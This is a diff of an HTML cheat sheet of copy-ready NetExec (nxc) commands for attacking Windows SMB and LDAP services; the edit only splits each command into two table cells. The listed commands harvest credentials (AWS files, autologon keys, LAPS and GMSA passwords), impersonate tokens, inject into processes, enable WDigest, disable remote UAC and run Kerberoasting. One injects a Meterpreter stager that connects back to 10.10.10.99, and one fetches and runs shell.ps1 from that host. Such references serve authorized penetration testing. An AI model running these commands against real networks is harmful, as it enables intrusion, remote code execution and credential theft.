+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M eventlog_creds</td><td class="desc">Search Windows event logs for credentials</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M aws_credentials</td><td class="desc">Find AWS credential files on target</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M notepad++</td><td class="desc">Retrieve unsaved Notepad++ buffer files</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M recent_files</td><td class="desc">List recently accessed files</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M snipped</td><td class="desc">Retrieve Snipping Tool temporary files</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>SMB Modules — Enumeration (High Priv)</h2>
 <table>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M wcc</td><td class="desc">Security config checks (WCC)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M uac</td><td class="desc">Check UAC configuration</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M ntlmv1</td><td class="desc">Check if NTLMv1 is enabled</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M runasppl</td><td class="desc">Check if LSASS runs as PPL</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M install_elevated</td><td class="desc">Check AlwaysInstallElevated registry key</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M bitlocker</td><td class="desc">Enumerate BitLocker status on drives</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M hyperv-host</td><td class="desc">Check if host is a Hyper-V hypervisor</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M enum_dns</td><td class="desc">Enumerate DNS records via WMI</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M get_netconnections</td><td class="desc">List active network connections</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M security-questions</td><td class="desc">Retrieve Windows security Q&A answers</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M reg-query -o REG_KEY='HKLM\SOFTWARE\...'</td><td class="desc">Query remote registry key</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M reg-winlogon</td><td class="desc">Read autologon credentials from registry</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M test_connection</td><td class="desc">Test SMB connectivity</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M wcc</td><td class="desc">Security config checks (WCC)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M uac</td><td class="desc">Check UAC configuration</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M ntlmv1</td><td class="desc">Check if NTLMv1 is enabled</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M runasppl</td><td class="desc">Check if LSASS runs as PPL</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M install_elevated</td><td class="desc">Check AlwaysInstallElevated registry key</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M bitlocker</td><td class="desc">Enumerate BitLocker status on drives</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M hyperv-host</td><td class="desc">Check if host is a Hyper-V hypervisor</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M enum_dns</td><td class="desc">Enumerate DNS records via WMI</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M get_netconnections</td><td class="desc">List active network connections</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M security-questions</td><td class="desc">Retrieve Windows security Q&A answers</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M reg-query -o REG_KEY='HKLM\SOFTWARE\...'</td><td class="desc">Query remote registry key</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M reg-winlogon</td><td class="desc">Read autologon credentials from registry</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M test_connection</td><td class="desc">Test SMB connectivity</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>SMB Modules — Persistence &amp; Execution (High Priv)</h2>
 <table>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M impersonate</td><td class="desc">List and impersonate tokens of logged-on users</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M impersonate -o TOKEN=1 EXEC="whoami"</td><td class="desc">Impersonate token and execute command</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M pi -o USER=targetuser COMMAND="whoami"</td><td class="desc">Process injection — run as logged-on user</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M schtask_as -o USER=targetuser CMD="whoami"</td><td class="desc">Execute scheduled task as a logged-on user</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M rdp -o ACTION=enable</td><td class="desc">Enable RDP</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M rdp -o ACTION=disable</td><td class="desc">Disable RDP</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M shadowrdp -o ACTION=enable</td><td class="desc">Enable Shadow RDP (silent monitoring)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M wdigest -o ACTION=enable</td><td class="desc">Enable WDigest plaintext creds in LSASS</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M remote-uac -o ACTION=disable</td><td class="desc">Disable remote UAC</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M empire_exec -o LISTENER=NXCTest</td><td class="desc">Deploy Empire agent via Empire REST API</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M met_inject -o LHOST=10.10.10.99 LPORT=4444</td><td class="desc">Inject Meterpreter stager into memory</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M web_delivery -o URL=http://10.10.10.99/shell.ps1</td><td class="desc">Metasploit web_delivery payload kickoff</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M impersonate</td><td class="desc">List and impersonate tokens of logged-on users</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M impersonate -o TOKEN=1 EXEC="whoami"</td><td class="desc">Impersonate token and execute command</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M pi -o USER=targetuser COMMAND="whoami"</td><td class="desc">Process injection — run as logged-on user</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M schtask_as -o USER=targetuser CMD="whoami"</td><td class="desc">Execute scheduled task as a logged-on user</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M rdp -o ACTION=enable</td><td class="desc">Enable RDP</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M rdp -o ACTION=disable</td><td class="desc">Disable RDP</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M shadowrdp -o ACTION=enable</td><td class="desc">Enable Shadow RDP (silent monitoring)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M wdigest -o ACTION=enable</td><td class="desc">Enable WDigest plaintext creds in LSASS</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M remote-uac -o ACTION=disable</td><td class="desc">Disable remote UAC</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M empire_exec -o LISTENER=NXCTest</td><td class="desc">Deploy Empire agent via Empire REST API</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M met_inject -o LHOST=10.10.10.99 LPORT=4444</td><td class="desc">Inject Meterpreter stager into memory</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M web_delivery -o URL=http://10.10.10.99/shell.ps1</td><td class="desc">Metasploit web_delivery payload kickoff</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 </div><!-- /smb -->
@@ -305,71 +306,71 @@
 
 <h2>Auth &amp; Basic Queries</h2>
 <table>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u '' -p ''</td><td class="desc">Anonymous LDAP bind</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p 'Pass' -d DOMAIN</td><td class="desc">Authenticated LDAP</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p 'Pass' -d DOMAIN -k</td><td class="desc">Kerberos auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -H NTHASH -d DOMAIN</td><td class="desc">Pass-the-Hash</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u '' -p ''</td><td class="desc">Anonymous LDAP bind</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p 'Pass' -d DOMAIN</td><td class="desc">Authenticated LDAP</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p 'Pass' -d DOMAIN -k</td><td class="desc">Kerberos auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -H NTHASH -d DOMAIN</td><td class="desc">Pass-the-Hash</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>User &amp; Group Enumeration</h2>
 <table>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --users</td><td class="desc">Enumerate all users</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --users-export users.txt</td><td class="desc">Export users to file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --active-users</td><td class="desc">Enabled users only</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --groups</td><td class="desc">Enumerate all groups</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --computers</td><td class="desc">Enumerate all computers</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --dc-list</td><td class="desc">List domain controllers</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --get-sid</td><td class="desc">Get domain SID</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --admin-count</td><td class="desc">Users with adminCount=1 (privileged)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --trusted-for-delegation</td><td class="desc">Accounts trusted for unconstrained delegation</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --password-not-required</td><td class="desc">Accounts that do not require a password</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --find-delegation</td><td class="desc">Find all delegation relationships</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --query "(name=targetuser)" "cn,sAMAccountName"</td><td class="desc">Custom LDAP filter query with attributes</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --base-dn "OU=Staff,DC=domain,DC=local"</td><td class="desc">Set custom base DN for queries</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --users</td><td class="desc">Enumerate all users</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --users-export users.txt</td><td class="desc">Export users to file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --active-users</td><td class="desc">Enabled users only</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --groups</td><td class="desc">Enumerate all groups</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --computers</td><td class="desc">Enumerate all computers</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --dc-list</td><td class="desc">List domain controllers</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --get-sid</td><td class="desc">Get domain SID</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --admin-count</td><td class="desc">Users with adminCount=1 (privileged)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --trusted-for-delegation</td><td class="desc">Accounts trusted for unconstrained delegation</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --password-not-required</td><td class="desc">Accounts that do not require a password</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --find-delegation</td><td class="desc">Find all delegation relationships</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --query "(name=targetuser)" "cn,sAMAccountName"</td><td class="desc">Custom LDAP filter query with attributes</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --base-dn "OU=Staff,DC=domain,DC=local"</td><td class="desc">Set custom base DN for queries</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>Kerberos Attacks &amp; BloodHound</h2>
 <table>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --kerberoasting tgs.hash</td><td class="desc">Kerberoasting — request TGS for SPN accounts</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u '' -p '' --asreproast asrep.hash</td><td class="desc">AS-REP Roasting — no auth needed (anonymous)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --asreproast asrep.hash</td><td class="desc">AS-REP Roasting with auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --bloodhound -c All</td><td class="desc">BloodHound collection — all methods</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --bloodhound -c Default</td><td class="desc">BloodHound — default collection</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --bloodhound -c DCOnly</td><td class="desc">BloodHound — DC-only (less noisy)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --bloodhound -c Group,ACL,LocalAdmin</td><td class="desc">BloodHound — specific collection methods</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --bloodhound --dns-server 192.168.1.1 --dns-tcp</td><td class="desc">BloodHound with custom DNS server</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --kerberoasting tgs.hash</td><td class="desc">Kerberoasting — request TGS for SPN accounts</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u '' -p '' --asreproast asrep.hash</td><td class="desc">AS-REP Roasting — no auth needed (anonymous)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --asreproast asrep.hash</td><td class="desc">AS-REP Roasting with auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --bloodhound -c All</td><td class="desc">BloodHound collection — all methods</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --bloodhound -c Default</td><td class="desc">BloodHound — default collection</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --bloodhound -c DCOnly</td><td class="desc">BloodHound — DC-only (less noisy)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --bloodhound -c Group,ACL,LocalAdmin</td><td class="desc">BloodHound — specific collection methods</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --bloodhound --dns-server 192.168.1.1 --dns-tcp</td><td class="desc">BloodHound with custom DNS server</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>GMSA</h2>
 <table>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --gmsa</td><td class="desc">Enumerate GMSA accounts and read passwords</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --gmsa-convert-id gMSA_name</td><td class="desc">Convert GMSA account ID</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass --gmsa-decrypt-lsa lsa_data</td><td class="desc">Decrypt GMSA password from LSA blob</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --gmsa</td><td class="desc">Enumerate GMSA accounts and read passwords</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --gmsa-convert-id gMSA_name</td><td class="desc">Convert GMSA account ID</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass --gmsa-decrypt-lsa lsa_data</td><td class="desc">Decrypt GMSA password from LSA blob</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>LDAP Modules</h2>
 <table>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M adcs</td><td class="desc">Find ADCS/PKI infrastructure</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M daclread -o TARGET=targetuser</td><td class="desc">Read DACLs on AD objects</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M enum_trusts</td><td class="desc">Enumerate domain trust relationships</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M find-computer -o HOST=*server*</td><td class="desc">Find computers by name pattern</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M get-desc-users</td><td class="desc">Get user description fields (often contain passwords)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M get-network</td><td class="desc">Enumerate DNS records and IP ranges via LDAP</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M get-unixUserPassword</td><td class="desc">Find accounts with unixUserPassword attribute</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M get-userPassword</td><td class="desc">Find accounts with userPassword attribute</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M groupmembership -o USER=targetuser</td><td class="desc">Get all groups user belongs to</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M laps</td><td class="desc">Read LAPS passwords</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M ldap-checker</td><td class="desc">Check LDAP signing and channel binding requirements</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M maq</td><td class="desc">Get MachineAccountQuota (default=10)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M obsolete</td><td class="desc">Find obsolete/legacy OS versions</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M pre2k</td><td class="desc">Find pre-Windows 2000 compatible machine accounts</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M pso</td><td class="desc">Enumerate Fine-Grained Password Policies (PSO)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M sccm</td><td class="desc">Enumerate SCCM/MECM infrastructure via LDAP</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M subnets</td><td class="desc">Enumerate AD Sites and Subnets</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
